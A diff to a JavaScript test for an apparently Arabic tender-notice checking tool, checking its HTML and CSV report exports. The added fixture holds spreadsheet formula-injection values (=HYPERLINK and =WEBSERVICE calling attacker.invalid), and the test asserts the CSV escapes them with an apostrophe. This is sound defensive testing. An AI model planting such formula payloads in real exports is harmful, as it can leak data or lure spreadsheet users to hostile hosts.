@@ -123,7 +123,7 @@ test("all seven visible controls execute their click handlers and export actions
   const report = { document_name: "notice.txt", deadline: "2027-02-15", deadline_time: "10:00",
     requirements: [{ id: "R1", category: "tax_compliance", description: "شهادة جبائية",
       mandatory: true, evidence: { excerpt: "يجب تقديم شهادة جبائية" }, status: "unverified" }],
-    risks: [{ code: "CHECK", detail: "تحقق من الأصل", severity: "medium" }],
+    risks: [{ code: "CHECK", detail: "تحقق من الأصل", severity: "medium" }, { code: "=HYPERLINK(\"https://attacker.invalid\",\"open\")", detail: "  =WEBSERVICE(\"https://attacker.invalid\")", severity: "high" }],
     disclaimer: "فحص أولي فقط" };
   const sandbox = {
     document, FormData, Blob, JSON, Date, URL: fakeURL, setTimeout: (fn) => { fn(); return 1; },
@@ -150,6 +150,20 @@ test("all seven visible controls execute their click handlers and export actions
   await elements.get("csvReport").dispatch("click");
   await elements.get("download").dispatch("click");
   assert.equal(downloads.length, 3);
+  assert.equal(downloads[0].type, "text/html;charset=utf-8");
+  const htmlReport = await downloads[0].text();
+  assert.match(htmlReport, /تقرير فحص المناقصة/);
+  assert.match(htmlReport, /تحقق من الأصل/);
+  assert.equal(downloads[1].type, "text/csv;charset=utf-8");
+  const csvReport = await downloads[1].text();
+  const csvBytes = new Uint8Array(await downloads[1].arrayBuffer());
+  assert.deepEqual(Array.from(csvBytes.slice(0, 3)), [0xef, 0xbb, 0xbf]);
+  assert.match(csvReport, /\r\n/);
+  assert.doesNotMatch(csvReport, /\\r\\n/);
+  assert.match(csvReport, /CHECK/);
+  assert.match(csvReport, /خطر/);
+  assert.match(csvReport, /'=HYPERLINK/);
+  assert.match(csvReport, /'  =WEBSERVICE/);
   await elements.get("clear").dispatch("click");
   assert.equal(elements.get("source").value, "");
   assert.equal(elements.get("output").classList.contains("hidden"), true);
